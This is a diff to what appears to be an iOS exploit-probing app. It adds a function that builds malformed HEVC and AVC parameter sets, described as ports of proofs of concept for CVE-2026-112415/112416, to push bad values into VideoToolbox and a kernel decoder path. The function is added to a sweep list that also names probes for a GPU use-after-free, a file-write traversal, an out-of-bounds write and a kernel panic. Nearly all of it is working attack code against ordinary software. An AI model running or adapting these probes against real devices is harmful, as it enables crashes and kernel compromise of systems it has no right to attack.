@@ -7544,6 +7544,74 @@ static void ipcreq_probe(void)
     pthread_mutex_destroy(&g_ipcS.lock);
 }
 
+
+// ===== vtstream_probe: CVE-2026-112415/112416 VideoToolbox param-set fuzz =====
+// Port of cinder27 PoCs: HEVC out-of-range layer_id in VPS/SPS NAL header and
+// AVC stream with hundreds of slice NALs, driven through
+// CMVideoFormatDescriptionCreateFrom*ParameterSets. Bad values reach the
+// AVE2 decoder path (kernel) on session decode. Sweep boundaries.
+static void vtstream_probe(void)
+{
+    sum_line("vtstream: 112415/112416 start");
+    printf("[vtst] HEVC layer-id sweep + AVC slice-count sweep\n");
+
+    // ---- 112415: HEVC layer id outside validated range ----
+    static const uint8_t layer_ids[] = {0x00,0x01,0x20,0x3E,0x3F,0x40,0x7F,0x80,0xBF,0xC0,0xFF};
+    for (unsigned li = 0; li < sizeof(layer_ids); li++) {
+        uint8_t lid = layer_ids[li];
+        uint8_t data[64]; size_t n = 0;
+        memcpy(data+n, "\x00\x00\x00\x01", 4); n += 4;
+        uint8_t vps[] = {0x40,0x01,lid,0x0C,0x01,0xFF,0xFF,0x01,0x60};
+        memcpy(data+n, vps, sizeof(vps)); n += sizeof(vps);
+        memcpy(data+n, "\x00\x00\x00\x01", 4); n += 4;
+        uint8_t sps[] = {0x42,0x01,lid,0x01,0x60,0x00};
+        memcpy(data+n, sps, sizeof(sps)); n += sizeof(sps);
+        memset(data+n, 0, 16); n += 16;
+        CMFormatDescriptionRef fmt = NULL;
+        const uint8_t *ptr = data;
+        OSStatus st = CMVideoFormatDescriptionCreateFromHEVCParameterSets(
+            kCFAllocatorDefault, 1, &ptr, (size_t[]){n}, 4, NULL, &fmt);
+        printf("[vtst] hevc layer=0x%02x status=%d%s\n", lid, (int)st,
+               (st == noErr && fmt) ? " <<<ACCEPTED" : "");
+        if (fmt) {
+            CMVideoDimensions d = CMVideoFormatDescriptionGetDimensions(fmt);
+            printf("[vtst]   dims %dx%d\n", d.width, d.height);
+            CFRelease(fmt);
+        }
+    }
+
+    // ---- 112416: AVC many-slice param-set parse ----
+    static const int slice_counts[] = {64, 128, 256, 512, 900, 1024, 1500, 2048};
+    for (unsigned si = 0; si < sizeof(slice_counts)/sizeof(slice_counts[0]); si++) {
+        int sc = slice_counts[si];
+        size_t cap = 64 + (size_t)sc * 12;
+        uint8_t *data = malloc(cap); size_t n = 0;
+        memcpy(data+n, "\x00\x00\x00\x01", 4); n += 4;
+        uint8_t sps[] = {0x67,0x42,0x00,0x1E,0xE8,0x38,0x00};
+        memcpy(data+n, sps, sizeof(sps)); n += sizeof(sps);
+        memset(data+n, 0, 8); n += 8;
+        memcpy(data+n, "\x00\x00\x00\x01", 4); n += 4;
+        uint8_t pps[] = {0x68,0xCE,0x38,0x80};
+        memcpy(data+n, pps, sizeof(pps)); n += sizeof(pps);
+        for (int i = 0; i < sc; i++) {
+            memcpy(data+n, "\x00\x00\x00\x01", 4); n += 4;
+            uint8_t sl[] = {0x65, (uint8_t)(0x88 | (i & 3)), 0x84, 0x00};
+            memcpy(data+n, sl, sizeof(sl)); n += sizeof(sl);
+            memset(data+n, 0, 4); n += 4;
+        }
+        CMFormatDescriptionRef fmt = NULL;
+        const uint8_t *ptr = data;
+        OSStatus st = CMVideoFormatDescriptionCreateFromH264ParameterSets(
+            kCFAllocatorDefault, 1, &ptr, (size_t[]){4}, 4, &fmt);
+        printf("[vtst] avc slices=%d status=%d%s\n", sc, (int)st,
+               (st == noErr && fmt) ? " <<<ACCEPTED" : "");
+        if (fmt) CFRelease(fmt);
+        free(data);
+    }
+    sum_line("vtstream: done");
+    printf("[vtst] done - no fault\n");
+}
+
 @interface RootVC : UIViewController
 - (void)copyLog;
 - (UIButton *)roundedButton:(NSString *)t color:(UIColor *)c frame:(CGRect)f;
@@ -7719,6 +7787,7 @@ static void ipcreq_probe(void)
         SWEEP_PHASE(iogpu_uaf_probe);       // 64788 IOGPUFamily kalloc.256 UAF via Metal - LAST (app-abort risk)
         SWEEP_PHASE(mediaremoted_probe);  // 43723 mediaremoted traversal file-write (mobile)
         SWEEP_PHASE(cgshading_probe);     // 112611 CoreGraphics shading OOB write (userspace, may crash app)
+        SWEEP_PHASE(vtstream_probe);      // 112415/112416 HEVC layer-id + AVC slices param-set fuzz
         SWEEP_PHASE(msgpeek_probe);        // SCM_RIGHTS MSG_PEEK cluster-zero PANIC - absolute LAST
 #undef SWEEP_PHASE
         sum_line("=== SWEEP COMPLETE - kernel alive ===");
